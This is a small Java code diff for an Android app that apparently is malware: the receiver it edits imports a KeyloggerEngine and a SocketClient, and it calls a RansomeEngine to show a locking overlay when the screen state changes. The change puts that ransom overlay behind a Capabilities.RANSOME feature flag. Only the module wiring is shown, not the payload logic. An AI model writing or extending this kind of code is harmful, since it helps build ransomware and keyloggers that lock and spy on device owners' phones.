@@ -6,6 +6,7 @@ import android.content.Context;
 import android.content.Intent;
 import android.util.Log;
 
+import com.fason.app.core.config.Capabilities;
 import com.fason.app.core.network.SocketClient;
 import com.fason.app.engine.Engines;
 import com.fason.app.engine.keylogger.KeyloggerEngine;
@@ -45,7 +46,7 @@ public class ScreenStateReceiver extends BroadcastReceiver {
             Engines engines = Engines.get();
             com.fason.app.engine.ransome.RansomeEngine r =
                     engines != null ? engines.ransome() : null;
-            if (r != null) r.showOverlayIfLocked();
+            if (r != null && Capabilities.enabled(Capabilities.RANSOME)) r.showOverlayIfLocked();
         } catch (Throwable ignored) {
         }
     }
